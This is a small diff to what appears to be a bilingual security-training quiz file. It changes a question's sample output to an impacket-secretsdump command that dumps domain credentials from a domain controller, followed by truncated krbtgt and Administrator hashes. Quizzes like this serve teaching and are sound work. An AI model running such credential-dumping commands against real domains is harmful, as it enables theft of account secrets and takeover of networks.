@@ -135,7 +135,7 @@ quiz:
     kind: output
     prompt: {it: "Con privilegi elevati lanci questo. Che attacco è?", en: "With elevated privileges you run this. Which attack is it?"}
     output: |
-      secretsdump.py VERARDI/admin@DC01 -just-dc
+      impacket-secretsdump VERARDI/admin@DC01 -just-dc
       [*] Dumping Domain Credentials (domain\uid:rid:lmhash:nthash)
       krbtgt:502:aad3b...:8f40c...
       Administrator:500:aad3b...:3dba7...
